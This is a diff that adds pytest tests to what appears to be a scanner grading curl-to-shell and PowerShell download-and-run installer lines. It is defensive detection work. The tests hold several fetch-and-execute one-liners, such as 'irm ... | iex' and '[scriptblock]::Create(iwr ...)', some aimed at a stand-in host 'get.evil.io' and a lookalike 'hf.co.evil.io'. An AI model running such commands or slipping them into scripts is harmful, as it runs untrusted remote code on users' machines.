@@ -268,3 +268,25 @@ def test_more_forms_placeholders_drop(line):
 def test_more_forms_official_installer_is_high():
     found = _pipe(f"curl -LsSf {OFFICIAL_SH} | zsh", "lib/setup.sh")
     assert [f.severity for f in found] == ["high"], found
+
+
+@pytest.mark.parametrize("host", ["hf.co", "huggingface.co"])
+def test_vendor_ps1_twin_downgrades_like_its_sh(host):
+    sh = _pipe(f"curl -LsSf https://{host}/cli/install.sh | bash", "lib/setup.sh")
+    ps = _pipe(f"[scriptblock]::Create((iwr https://{host}/cli/install.ps1).Content)",
+               "lib/setup.ps1")
+    irm = _pipe(f"irm https://{host}/cli/install.ps1 | iex", "lib/setup.ps1")
+    assert [f.severity for f in sh] == ["high"], sh
+    assert [f.severity for f in ps] == [f.severity for f in sh], ps
+    assert [f.severity for f in irm] == [f.severity for f in sh], irm
+
+
+@pytest.mark.parametrize("line", [
+    "[scriptblock]::Create((iwr https://get.evil.io/cli/install.ps1).Content)",
+    "irm https://get.evil.io/cli/install.ps1 | iex",
+    "irm https://hf.co.evil.io/cli/install.ps1 | iex",
+    "irm http://hf.co/cli/install.ps1 | iex",
+])
+def test_unlisted_ps1_stays_critical(line):
+    found = _pipe(line, "lib/setup.ps1")
+    assert [f.severity for f in found] == ["critical"], (line, found)
